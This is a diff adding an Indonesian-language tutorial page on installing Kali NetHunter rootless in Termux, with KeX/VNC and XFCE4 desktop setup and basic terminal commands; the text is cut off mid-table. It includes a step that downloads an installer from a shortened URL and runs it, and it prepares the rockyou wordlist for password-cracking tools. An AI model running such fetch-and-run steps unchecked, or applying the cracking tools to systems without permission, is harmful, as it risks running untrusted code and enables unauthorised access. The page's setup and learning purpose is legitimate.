+  <symbol id="logo-xfce" viewBox="0 0 100 100"><path d="M30 78 C20 78 15 71 15 62 C15 42 29 26 52 26 C73 26 86 39 86 56 C86 69 75 78 57 78 Z" fill="url(#xfGrad)"/><path d="M15 62 C7 58 5 49 10 41" fill="none" stroke="#3d5f9e" stroke-width="5" stroke-linecap="round"/><g stroke="#fff" stroke-width="4.5" stroke-linecap="round" fill="none"><path d="M36 42 L47 53 M47 42 L36 53"/><path d="M55 38 L66 49 M66 38 L55 49"/><path d="M70 50 L80 60 M80 50 L70 60"/></g></symbol>
+
+  <symbol id="i-radar" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><circle cx="12" cy="12" r="4.5"/><path d="M12 3v3M21 12h-3M12 21v-3M3 12h3"/><circle cx="16" cy="8" r="1.2" fill="currentColor" stroke="none"/></symbol>
+  <symbol id="i-globe" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><ellipse cx="12" cy="12" rx="4.2" ry="9"/><path d="M3 12h18"/></symbol>
+  <symbol id="i-db" viewBox="0 0 24 24"><ellipse cx="12" cy="5.5" rx="7" ry="2.8"/><path d="M5 5.5v13c0 1.6 3.1 2.8 7 2.8s7-1.2 7-2.8v-13"/><path d="M5 12c0 1.6 3.1 2.8 7 2.8s7-1.2 7-2.8"/></symbol>
+  <symbol id="i-folder" viewBox="0 0 24 24"><path d="M3 7V6c0-1.1.9-2 2-2h4l2 2.5h8c1.1 0 2 .9 2 2V18c0 1.1-.9 2-2 2H5c-1.1 0-2-.9-2-2V7z"/><circle cx="13.5" cy="13" r="2.8"/><path d="M15.8 15.3L18.2 17.7"/></symbol>
+  <symbol id="i-bolt" viewBox="0 0 24 24"><path d="M13 2L4.5 13.5H11L10 22l8.5-11.5H12L13 2z"/></symbol>
+  <symbol id="i-skull" viewBox="0 0 24 24"><path d="M12 3a7 7 0 0 0-7 7c0 2.4 1.2 4.5 3 5.7V19c0 .6.4 1 1 1h6c.6 0 1-.4 1-1v-3.3c1.8-1.2 3-3.3 3-5.7a7 7 0 0 0-7-7z"/><circle cx="9.5" cy="10.5" r="1.4"/><circle cx="14.5" cy="10.5" r="1.4"/><path d="M10 20v-1.6M14 20v-1.6"/></symbol>
+  <symbol id="i-key" viewBox="0 0 24 24"><circle cx="8" cy="15" r="4"/><path d="M11 12L20 3M16.5 6.5l2.5 2.5M13.5 9.5l2 2"/></symbol>
+  <symbol id="i-wifi" viewBox="0 0 24 24"><path d="M2.5 8.5C8 3.6 16 3.6 21.5 8.5M5.5 12C9.5 8.6 14.5 8.6 18.5 12M8.5 15.5c2-1.8 5-1.8 7 0"/><circle cx="12" cy="19" r="1.3" fill="currentColor" stroke="none"/></symbol>
+  <symbol id="i-lock" viewBox="0 0 24 24"><rect x="5" y="10.5" width="14" height="9.5" rx="2.5"/><path d="M8 10.5V8a4 4 0 0 1 8 0v2.5"/><circle cx="12" cy="15.2" r="1.6"/></symbol>
+  <symbol id="i-bug" viewBox="0 0 24 24"><path d="M9.5 10.5c0-2 1-3.5 2.5-3.5s2.5 1.5 2.5 3.5v5c0 2-1 3.5-2.5 3.5s-2.5-1.5-2.5-3.5v-5z"/><path d="M12 7V4.5M9 8L6.5 6M15 8l2.5-2M6.5 12H4M20 12h-2.5M7 16l-2.5 2M17 16l2.5 2"/><circle cx="12" cy="5" r="1.5"/></symbol>
+  <symbol id="i-search" viewBox="0 0 24 24"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l5.5 5.5"/></symbol>
+  <symbol id="i-term" viewBox="0 0 24 24"><rect x="3" y="4.5" width="18" height="15" rx="2.5"/><path d="M7 9l3.5 3L7 15M12.5 15H17"/></symbol>
+  <symbol id="i-eye" viewBox="0 0 24 24"><path d="M2.5 12S6 5.5 12 5.5 21.5 12 21.5 12 18 18.5 12 18.5 2.5 12 2.5 12z"/><circle cx="12" cy="12" r="3"/></symbol>
+  <symbol id="i-antenna" viewBox="0 0 24 24"><circle cx="12" cy="8.5" r="1.8"/><path d="M12 10.3V21M8.5 21h7"/><path d="M8.2 11.7a4.6 4.6 0 0 1 7.6 0M5.5 14.2a8.2 8.2 0 0 1 13 0"/></symbol>
+  <symbol id="i-shield" viewBox="0 0 24 24"><path d="M12 3l7.5 2.8v5.4c0 4.6-3 8.1-7.5 9.8-4.5-1.7-7.5-5.2-7.5-9.8V5.8L12 3z"/><path d="M9 12l2.2 2.2L15.5 10"/></symbol>
+  <symbol id="i-image" viewBox="0 0 24 24"><rect x="3.5" y="4.5" width="17" height="15" rx="2.5"/><circle cx="9" cy="10" r="1.8"/><path d="M3.5 16.5L9 12l4 3.5 3.5-3 4 3.5"/></symbol>
+  <symbol id="i-chip" viewBox="0 0 24 24"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 4v3M15 4v3M9 17v3M15 17v3M4 9h3M4 15h3M17 9h3M17 15h3"/></symbol>
+  <symbol id="i-box" viewBox="0 0 24 24"><path d="M12 3l8 4.5v9L12 21l-8-4.5v-9L12 3z"/><path d="M12 12l8-4.5M12 12L4 7.5M12 12v9"/></symbol>
+  <symbol id="i-mac" viewBox="0 0 24 24"><rect x="6" y="3" width="12" height="18" rx="2.5"/><path d="M10.5 17.5h3M6.8 9.5L3 12.5M17.2 9.5L21 12.5"/></symbol>
+  <symbol id="i-onion" viewBox="0 0 24 24"><circle cx="12" cy="13.5" r="7.5"/><circle cx="12" cy="13.5" r="4.5"/><circle cx="12" cy="13.5" r="1.6"/><path d="M12 6C12 4 13.5 2.5 15.5 2.5 15.5 4.8 14 6 12 6z"/></symbol>
+  <symbol id="i-firewall" viewBox="0 0 24 24"><rect x="3.5" y="5.5" width="17" height="13" rx="1.2"/><path d="M3.5 9.8h17M3.5 14.2h17M9.2 5.5v4.3M14.8 9.8v4.4M9.2 14.2v4.3"/></symbol>
+  <symbol id="i-shuffle" viewBox="0 0 24 24"><path d="M3 7h4l10 10h4M3 17h4L17 7h4"/><path d="M18 4l3 3-3 3M18 14l3 3-3 3"/></symbol>
+  <symbol id="i-copy" viewBox="0 0 24 24"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M15 5H7a2 2 0 0 0-2 2v8"/></symbol>
+  <symbol id="i-up" viewBox="0 0 24 24"><path d="M12 19V5M5.5 11.5L12 5l6.5 6.5"/></symbol>
+  <symbol id="i-chev" viewBox="0 0 24 24"><path d="M6 9l6 6 6-6"/></symbol>
+  <symbol id="i-wrench" viewBox="0 0 24 24"><path d="M14.5 6.5a4.5 4.5 0 0 0-6.1 5.6L3 17.6V21h3.4l5.5-5.5a4.5 4.5 0 0 0 5.6-6.1L14 13l-3-3 3.5-3.5z"/></symbol>
+  <symbol id="i-alert" viewBox="0 0 24 24"><path d="M12 3L1.8 20.5h20.4L12 3z"/><path d="M12 9.5v4.5"/><circle cx="12" cy="17" r="1" fill="currentColor" stroke="none"/></symbol>
+  <symbol id="i-check" viewBox="0 0 24 24"><path d="M4 12.5l5 5L20 6.5"/></symbol>
+  <symbol id="i-info" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><circle cx="12" cy="8" r="1" fill="currentColor" stroke="none"/></symbol>
+  <symbol id="i-arrow-l" viewBox="0 0 24 24"><path d="M15 5l-7 7 7 7"/></symbol>
+  <symbol id="i-arrow-r" viewBox="0 0 24 24"><path d="M9 5l7 7-7 7"/></symbol>
+</defs>
+</svg>
+
+<!-- ====== HEADER ====== -->
+<header id="siteHeader">
+  <div class="hdr-in">
+    <a class="brand" href="#home" aria-label="Beranda NetHunter ID">
+      <svg class="brand-logo" viewBox="0 0 100 100"><use href="#logo-kali"/></svg>
+      <span>NetHunter<span class="brand-id">ID</span></span>
+    </a>
+    <nav class="main-nav" aria-label="Navigasi utama">
+      <a href="#home">Beranda</a>
+      <a href="#panel-panduan">Panduan</a>
+      <a href="#panel-dasar">Dasar Terminal</a>
+      <a href="#panel-tools">Tools</a>
+      <a href="#panel-faq">FAQ</a>
+    </nav>
+    <a href="#panel-panduan" class="btn btn-primary hdr-cta"><svg class="icon st-ic"><use href="#i-bolt"/></svg>Mulai Instal</a>
+    <button id="burger" class="burger" aria-label="Buka menu" aria-expanded="false"><span></span><span></span><span></span></button>
+  </div>
+</header>
+
+<!-- ====== MENU SELULER ====== -->
+<nav id="mobileNav" aria-label="Menu seluler">
+  <a href="#home">Beranda</a>
+  <a href="#panel-panduan">Panduan</a>
+  <a href="#panel-dasar">Dasar Terminal</a>
+  <a href="#panel-tools">Database Tools</a>
+  <a href="#panel-faq">FAQ</a>
+  <a class="btn btn-primary" href="#panel-panduan">Mulai Instalasi</a>
+</nav>
+
+<main>
+<!-- ====== HERO ====== -->
+<section class="hero" id="home">
+  <svg class="hero-dragon" aria-hidden="true"><use href="#dragonShape"/></svg>
+  <div class="container hero-grid">
+    <div class="hero-copy reveal in">
+      <span class="kicker"><svg class="icon st-ic"><use href="#i-term"/></svg> Panduan Terminal · Bahasa Indonesia</span>
+      <h1>Instal &amp; Kuasai <span class="grad-text">Kali NetHunter</span> di Android via Termux</h1>
+      <p class="hero-desc">Panduan lengkap: instalasi NetHunter rootless, desktop XFCE4 lewat Termux-X11, sampai database 31 tools beserta <b>semua perintahnya</b> — dari kode kecil sampai kode terumit, siap salin.</p>
+      <div class="hero-chips">
+        <span class="chip"><svg class="icon st-ic"><use href="#i-check"/></svg> Tanpa Root</span>
+        <span class="chip"><svg class="icon st-ic"><use href="#i-check"/></svg> XFCE4 Desktop</span>
+        <span class="chip"><svg class="icon st-ic"><use href="#i-check"/></svg> Termux-X11</span>
+        <span class="chip"><svg class="icon st-ic"><use href="#i-check"/></svg> VNC / KeX</span>
+        <span class="chip"><svg class="icon st-ic"><use href="#i-check"/></svg> 8 Kategori Tools</span>
+      </div>
+      <div class="hero-cta">
+        <a href="#panel-panduan" class="btn btn-primary"><svg class="icon st-ic"><use href="#i-bolt"/></svg>Mulai Instalasi</a>
+        <a href="#panel-tools" class="btn btn-ghost"><svg class="icon st-ic"><use href="#i-search"/></svg>Database Tools</a>
+      </div>
+      <div class="hero-stats">
+        <div class="stat"><b>31</b><span>Tools</span></div>
+        <div class="stat"><b>250+</b><span>Perintah</span></div>
+        <div class="stat"><b>8</b><span>Langkah Instal</span></div>
+        <div class="stat"><b>0</b><span>Root</span></div>
+      </div>
+    </div>
+    <div class="reveal in">
+      <div class="term">
+        <div class="term-bar">
+          <span class="t-title">kali@nethunter: ~ — zsh</span>
+          <span class="dots" aria-hidden="true"><span class="dot r"></span><span class="dot y"></span><span class="dot g"></span></span>
+        </div>
+        <div class="term-body"><div id="termLines"></div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================================================
+     TAB SYSTEM UTAMA — tiap panel bisa digeser kanan/kiri
+     ============================================================ -->
+<section class="section" style="padding-top:10px">
+  <div class="container">
+    <div class="tabs" id="mainTabs">
+      <div class="tab-bar drag-x" role="tablist" aria-label="Pilih bagian">
+        <button class="tab-btn" role="tab" id="tab-panduan" aria-controls="panel-panduan" aria-selected="true"><svg class="icon st-ic"><use href="#i-bolt"/></svg>Panduan Instal</button>
+        <button class="tab-btn" role="tab" id="tab-dasar" aria-controls="panel-dasar" aria-selected="false"><svg class="icon st-ic"><use href="#i-term"/></svg>Dasar Terminal</button>
+        <button class="tab-btn" role="tab" id="tab-tools" aria-controls="panel-tools" aria-selected="false"><svg class="icon st-ic"><use href="#i-wrench"/></svg>Database Tools</button>
+        <button class="tab-btn" role="tab" id="tab-faq" aria-controls="panel-faq" aria-selected="false"><svg class="icon st-ic"><use href="#i-info"/></svg>FAQ</button>
+      </div>
+      <div class="tab-hint"><span class="swipe-arrows"><span>‹</span><span>›</span></span> Geser tab atau swipe panel ke kanan/kiri untuk pindah bagian</div>
+
+      <div class="tab-panels" id="tabPanels">
+
+        <!-- ================= PANEL: PANDUAN ================= -->
+        <div class="tab-panel active" id="panel-panduan" role="tabpanel" aria-labelledby="tab-panduan">
+
+          <!-- PERSYARATAN -->
+          <div id="syarat">
+            <div class="sec-head reveal">
+              <span class="kicker"><svg class="icon st-ic"><use href="#i-shield"/></svg> Sebelum Mulai</span>
+              <h2 class="sec-title">Persyaratan <span class="grad-text">Perangkat</span></h2>
+              <p class="sec-sub">Kali NetHunter rootless berjalan di dalam Termux tanpa root. Pastikan 4 hal ini supaya proses instalasi tidak macet.</p>
+            </div>
+            <div class="grid g4">
+              <div class="card spotlight reveal"><span class="cnum c-blue"><svg class="icon st-ic"><use href="#i-mac"/></svg></span><h3>Perangkat &amp; Android</h3><p>Android 7.0 ke atas. CPU ARM64 disarankan; RAM minimal 2 GB, idealnya 4 GB agar XFCE4 dan tool berat tidak lemot.</p></div>
+              <div class="card spotlight reveal"><span class="cnum c-purple"><svg class="icon st-ic"><use href="#i-db"/></svg></span><h3>Penyimpanan Kosong</h3><p>Sisakan minimal <b>8 GB</b> untuk varian <i>full</i>, ±3 GB untuk <i>minimal</i>, atau ±1 GB untuk <i>nano</i>.</p></div>
+              <div class="card spotlight reveal"><span class="cnum c-gold"><svg class="icon st-ic"><use href="#i-antenna"/></svg></span><h3>Internet Stabil</h3><p>Instaler mengunduh image Kali langsung dari server resmi. Koneksi terputus membuat ekstrak rootfs gagal.</p></div>
+              <div class="card spotlight reveal"><span class="cnum c-green"><svg class="icon st-ic"><use href="#i-check"/></svg></span><h3>Sumber Resmi</h3><p>Termux wajib diambil dari NetHunter Store atau F-Droid. Versi Play Store sudah tidak kompatibel.</p></div>
+            </div>
+            <div class="note danger"><svg class="icon st-ic"><use href="#i-alert"/></svg><span><b>Jangan pakai Termux dari Google Play Store.</b> Versi Play Store memakai signature berbeda sehingga penginstal NetHunter akan error.</span></div>
+            <div class="note info"><svg class="icon st-ic"><use href="#i-info"/></svg><span><b>Etika &amp; legalitas.</b> Semua materi di halaman ini untuk belajar pada perangkat dan jaringan milik sendiri atau dengan izin tertulis.</span></div>
+          </div>
+
+          <!-- INSTALASI -->
+          <div id="instalasi" style="margin-top:56px">
+            <div class="sec-head reveal">
+              <span class="kicker"><svg class="icon st-ic"><use href="#i-bolt"/></svg> Panduan 1</span>
+              <h2 class="sec-title">Cara Instal <span class="grad-text">Kali NetHunter</span> di Termux (Rootless)</h2>
+              <p class="sec-sub">Langkah resmi mengikuti dokumentasi kali.org — tanpa root, tanpa custom recovery.</p>
+            </div>
+
+            <div class="step reveal"><span class="step-num">1</span><h3>Pasang Termux &amp; aplikasi pendamping</h3><p class="step-desc">Buka <b>store.nethunter.com</b>, pasang NetHunter Store, lalu instal <b>Termux</b>, <b>NetHunter-KeX client</b>, dan <b>Hacker's Keyboard</b>. Alternatif: ambil Termux dari <b>f-droid.org</b>.</p></div>
+
+            <div class="step reveal"><span class="step-num">2</span><h3>Update paket &amp; siapkan storage</h3><p class="step-desc">Perbarui daftar paket Termux, izinkan akses penyimpanan, lalu pasang <b>wget</b>.</p>
+              <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Kode Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># izinkan Termux membaca storage HP (pilih IZINKAN)
+termux-setup-storage
+
+# perbarui semua paket Termux
+pkg update &amp;&amp; pkg upgrade -y
+
+# pasang wget
+pkg install wget -y</code></pre></div>
+            </div>
+
+            <div class="step reveal"><span class="step-num">3</span><h3>Unduh penginstal resmi NetHunter</h3><p class="step-desc">Satu perintah <b>wget</b> mengunduh skrip instalasi resmi dari dokumentasi kali.org.</p>
+              <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Kode Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>wget -O install-nethunter-termux https://offs.ec/2MceZWr</code></pre></div>
+            </div>
+
+            <div class="step reveal"><span class="step-num">4</span><h3>Jalankan penginstal</h3><p class="step-desc">Beri izin eksekusi lalu mulai instalasi. Pilih varian <b>full</b> untuk semua tools.</p>
+              <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Kode Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>chmod +x install-nethunter-termux
+./install-nethunter-termux</code></pre></div>
+              <div class="note warn"><svg class="icon st-ic"><use href="#i-alert"/></svg><span>Proses ini mengunduh ±1,4 GB rootfs lalu mengekstraknya — bisa 20–60 menit. Jangan tutup Termux dan aktifkan <i>stay awake</i>.</span></div>
+            </div>
+
+            <div class="step reveal"><span class="step-num">5</span><h3>Masuk ke Kali NetHunter</h3><p class="step-desc">Perintah <b>nethunter</b> (bisa disingkat <b>nh</b>) membawa kamu masuk ke shell Kali.</p>
+              <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Kode Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># masuk ke shell Kali NetHunter
+nethunter
+
+# di dalam Kali — perbarui sistem
+sudo apt update &amp;&amp; sudo apt full-upgrade -y</code></pre></div>
+            </div>
+
+            <div class="step reveal"><span class="step-num">6</span><h3>Instal metapackage tools (opsional)</h3>
+              <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Kode Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>sudo apt install kali-linux-default -y</code></pre></div>
+            </div>
+
+            <div class="step reveal"><span class="step-num">7</span><h3>Siapkan wordlist</h3><p class="step-desc">Rockyou masih terkompresi (.gz) — ekstrak dulu supaya bisa dipakai hydra, john, hashcat, dan aircrack-ng.</p>
+              <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Kode Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># lihat isi folder wordlist
+ls -lh /usr/share/wordlists
+
+# ekstrak rockyou.txt
+sudo gunzip -k /usr/share/wordlists/rockyou.txt.gz
+
+# cek ukurannya
+ls -lh /usr/share/wordlists/rockyou.txt</code></pre></div>
+            </div>
+
+            <div class="step reveal"><span class="step-num">8</span><h3>Verifikasi instalasi</h3>
+              <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Kode Verifikasi</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>cat /etc/os-release | head -n 2
+uname -a
+whoami
+sudo whoami
+df -h /data/data/com.termux</code></pre></div>
+            </div>
+
+            <h3 class="sec-title" style="font-size:1.3rem;margin-top:44px">Daftar lengkap perintah <span class="grad-text">nethunter / nh</span></h3>
+            <div class="scroll-shell">
+              <div class="table-scroll drag-x">
+                <table>
+                  <thead><tr><th>Perintah</th><th>Fungsi</th></tr></thead>
+                  <tbody>
+                    <tr><td><code>nethunter</code> / <code>nh</code></td><td>Masuk ke command line interface Kali NetHunter</td></tr>
+                    <tr><td><code>nethunter kex passwd</code></td><td>Mengatur password KeX (VNC) — wajib sebelum pemakaian pertama</td></tr>
+                    <tr><td><code>nethunter kex &amp;</code></td><td>Menjalankan desktop di latar belakang</td></tr>
+                    <tr><td><code>nethunter kex stop</code></td><td>Menghentikan sesi desktop</td></tr>
+                    <tr><td><code>nethunter -r</code></td><td>Masuk CLI sebagai root</td></tr>
+                    <tr><td><code>nethunter -r kex passwd</code></td><td>Mengatur password KeX untuk sesi root</td></tr>
+                    <tr><td><code>nethunter -r kex &amp;</code></td><td>Menjalankan desktop root di latar belakang</td></tr>
+                    <tr><td><code>nethunter -r kex stop</code></td><td>Menghentikan sesi desktop root</td></tr>
+                    <tr><td><code>nethunter -r kex kill</code></td><td>Membunuh semua sesi KeX yang macet</td></tr>
+                    <tr><td><code>nethunter &lt;perintah&gt;</code></td><td>Menjalankan satu perintah Kali langsung dari Termux</td></tr>
+                  </tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+
+          <!-- VNC -->
+          <div id="vnc" style="margin-top:56px">
+            <div class="sec-head reveal">
+              <span class="kicker"><svg class="icon st-ic"><use href="#i-eye"/></svg> Panduan 2</span>
+              <h2 class="sec-title">Buka GUI Kali via <span class="grad-text">NetHunter KeX (VNC)</span></h2>
+              <p class="sec-sub">KeX menampilkan desktop lengkap Kali di atas Android memakai protokol VNC lokal.</p>
+            </div>
+            <div class="step reveal"><span class="step-num">1</span><h3>Atur password KeX</h3>
+              <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Kode Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>nethunter kex passwd</code></pre></div>
+            </div>
+            <div class="step reveal"><span class="step-num">2</span><h3>Jalankan sesi desktop</h3>
+              <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Kode Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>nethunter kex &amp;
+
+# menghentikan nanti:
+nethunter kex stop</code></pre></div>
+            </div>
+            <div class="step reveal"><span class="step-num">3</span><h3>Hubungkan dari aplikasi KeX client</h3><p class="step-desc">Buka aplikasi <b>NetHunter KeX</b>, masukkan password, klik <b>Connect</b>. Alternatif VNC Viewer: alamat <b>127.0.0.1:1</b>.</p></div>
+            <div class="step reveal"><span class="step-num">4</span><h3>Variasi sesi root &amp; perbaikan</h3>
+              <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Kode Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># sesi root
+nethunter -r kex passwd
+nethunter -r kex &amp;
+nethunter -r kex stop
+
+# bunuh semua sesi lalu mulai ulang
+nethunter -r kex kill
+nethunter kex passwd &amp;&amp; nethunter kex &amp;</code></pre></div>
+            </div>
+          </div>
+
+          <!-- X11 -->
+          <div id="x11" style="margin-top:56px">
+            <div class="sec-head reveal">
+              <span class="kicker"><svg class="icon st-ic"><use href="#i-image"/></svg> Panduan 3</span>
+              <h2 class="sec-title">Desktop <span class="grad-text">XFCE4</span> via Termux-X11</h2>
+              <p class="sec-sub">Termux-X11 menampilkan X server asli di Android: lebih tajam dan responsif dibanding VNC.</p>
+            </div>
+            <div class="step reveal"><span class="step-num">1</span><h3>Pasang APK Termux:X11</h3><p class="step-desc">Unduh <b>termux-x11-default-release.apk</b> dari <b>github.com/termux/termux-x11/releases</b>, lalu instal. Wajib memasang APK Android + paket <code>termux-x11-nightly</code>.</p></div>
+            <div class="step reveal"><span class="step-num">2</span><h3>Pasang paket di Termux</h3>
+              <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Kode Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>pkg update -y
+pkg install x11-repo -y
+pkg install termux-x11-nightly -y
+pkg install xfce xfce4-terminal dbus pulseaudio -y</code></pre></div>
+            </div>
+            <div class="step reveal"><span class="step-num">3</span><h3>Jalankan X server + XFCE4</h3>
+              <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Kode Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># 1) jalankan X server di display :0
+termux-x11 :0 &amp;
+
+# 2) nyalakan audio
+pulseaudio --start --load="module-native-protocol-tcp auth-ip-acl=127.0.0.1 auth-anonymous=1" --exit-idle-time=999999
+
+# 3) mulai sesi XFCE4
+env DISPLAY=:0 dbus-launch --exit-with-session startxfce4</code></pre></div>
+            </div>
+            <div class="step reveal"><span class="step-num">4</span><h3>Desktop XFCE4 dari dalam Kali NetHunter</h3>
+              <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Kode Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># di Termux:
+termux-x11 :0 &amp;
+pulseaudio --start --load="module-native-protocol-tcp auth-ip-acl=127.0.0.1 auth-anonymous=1" --exit-idle-time=999999
+
+# masuk Kali, lalu:
+nethunter
+export DISPLAY=:0
+sudo apt update &amp;&amp; sudo apt install kali-desktop-xfce dbus-x11 -y
+startxfce4</code></pre></div>
+            </div>
+            <div class="step reveal"><span class="step-num">5</span><h3>Skrip peluncur otomatis</h3>
+              <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Kode Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>#!/data/data/com.termux/files/usr/bin/bash
+# start-desktop.sh — launcher XFCE4 Termux-X11
+pkill -f termux-x11 2>/dev/null
+termux-x11 :0 &amp;
+sleep 3
+pulseaudio --start --load="module-native-protocol-tcp auth-ip-acl=127.0.0.1 auth-anonymous=1" --exit-idle-time=999999
+env DISPLAY=:0 dbus-launch --exit-with-session startxfce4</code></pre></div>
+            </div>
+            <h3 class="sec-title" style="font-size:1.3rem;margin-top:44px">Opsi penting <span class="grad-text">termux-x11</span></h3>
+            <div class="scroll-shell">
+              <div class="table-scroll drag-x">
+                <table>
+                  <thead><tr><th>Opsi / Perintah</th><th>Fungsi</th></tr></thead>
+                  <tbody>
+                    <tr><td><code>termux-x11 :0</code></td><td>Menyalakan X server pada display 0</td></tr>
+                    <tr><td><code>-xstartup "perintah"</code></td><td>Menjalankan desktop otomatis bersama X server</td></tr>
+                    <tr><td><code>--shared-tmp</code></td><td>Berbagi /tmp — wajib untuk proot/chroot</td></tr>
+                    <tr><td><code>-legacy-drawing</code></td><td>Perbaikan layar hitam dengan kursor saja</td></tr>
+                    <tr><td><code>-force-bgra</code></td><td>Perbaikan warna terbalik pada sebagian GPU</td></tr>
+                    <tr><td><code>-dpi 120</code></td><td>Mengatur kepadatan tampilan</td></tr>
+                    <tr><td><code>pkill -f termux-x11</code></td><td>Mematikan X server</td></tr>
+                  </tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ================= PANEL: DASAR TERMINAL ================= -->
+        <div class="tab-panel" id="panel-dasar" role="tabpanel" aria-labelledby="tab-dasar">
+          <div class="sec-head">
+            <span class="kicker"><svg class="icon st-ic"><use href="#i-term"/></svg> Fondasi</span>
+            <h2 class="sec-title">Dasar Terminal — <span class="grad-text">kode kecil</span> wajib hafal</h2>
+            <p class="sec-sub">Semua perintah tools di tab berikutnya memakai fondasi ini.</p>
+          </div>
+
+          <h3 class="cat-head"><span class="cat-ico c-blue"><svg class="icon st-ic"><use href="#i-folder"/></svg></span> 1. Navigasi &amp; Informasi</h3>
+          <div class="scroll-shell"><div class="table-scroll drag-x"><table>
+            <thead><tr><th>Perintah</th><th>Fungsi</th><th>Contoh</th></tr></thead>
+            <tbody>
+              <tr><td><code>pwd</code></td><td>Tampilkan lokasi folder sekarang</td><td><code>pwd</code></td></tr>
+              <tr><td><code>ls -la</code></td><td>Daftar file lengkap + tersembunyi</td><td><code>ls -la /sdcard</code></td></tr>
+              <tr><td><code>cd</code></td><td>Pindah folder</td><td><code>cd ~/nethunter</code></td></tr>
+              <tr><td><code>cd -</code></td><td>Kembali ke folder sebelumnya</td><td><code>cd -</code></td></tr>
+              <tr><td><code>tree</code></td><td>Tampilkan pohon folder</td><td><code>tree -L 2</code></td></tr>
+              <tr><td><code>whoami</code></td><td>Nama user sekarang</td><td><code>whoami</code></td></tr>
+              <tr><td><code>uname -a</code></td><td>Info kernel &amp; arsitektur</td><td><code>uname -a</code></td></tr>
+              <tr><td><code>history</code></td><td>Riwayat perintah</td><td><code>history | tail -20</code></td></tr>
+            </tbody>
+          </table></div></div>
+
+          <h3 class="cat-head"><span class="cat-ico c-purple"><svg class="icon st-ic"><use href="#i-box"/></svg></span> 2. File &amp; Folder</h3>
+          <div class="scroll-shell"><div class="table-scroll drag-x"><table>
+            <thead><tr><th>Perintah</th><th>Fungsi</th><th>Contoh</th></tr></thead>
+            <tbody>
+              <tr><td><code>mkdir -p</code></td><td>Buat folder beranting</td><td><code>mkdir -p lab/recon</code></td></tr>
+              <tr><td><code>touch</code></td><td>Buat file kosong</td><td><code>touch catatan.txt</code></td></tr>
+              <tr><td><code>cp -r</code></td><td>Salin file/folder</td><td><code>cp -r lab backup-lab</code></td></tr>
+              <tr><td><code>mv</code></td><td>Pindah / ganti nama</td><td><code>mv lama.txt baru.txt</code></td></tr>
+              <tr><td><code>rm -rf</code></td><td>Hapus permanen (hati-hati!)</td><td><code>rm -rf folder-lama</code></td></tr>
+              <tr><td><code>cat</code></td><td>Tampilkan isi file</td><td><code>cat /etc/os-release</code></td></tr>
+              <tr><td><code>less</code></td><td>Baca file per halaman</td><td><code>less catatan.txt</code></td></tr>
+              <tr><td><code>head / tail</code></td><td>Potongan awal / akhir file</td><td><code>tail -20 akses.log</code></td></tr>
+              <tr><td><code>find</code></td><td>Cari file berdasarkan nama</td><td><code>find . -name "*.conf"</code></td></tr>
+              <tr><td><code>du -sh</code></td><td>Ukuran folder</td><td><code>du -sh ~/nethunter</code></td></tr>
+              <tr><td><code>df -h</code></td><td>Sisa penyimpanan</td><td><code>df -h</code></td></tr>
+            </tbody>
+          </table></div></div>
+
+          <h3 class="cat-head"><span class="cat-ico c-gold"><svg class="icon st-ic"><use href="#i-key"/></svg></span> 3. Hak Akses &amp; Editor</h3>
+          <div class="scroll-shell"><div class="table-scroll drag-x"><table>
+            <thead><tr><th>Perintah</th><th>Fungsi</th><th>Contoh</th></tr></thead>
+            <tbody>
+              <tr><td><code>chmod +x</code></td><td>Beri izin eksekusi</td><td><code>chmod +x start.sh</code></td></tr>
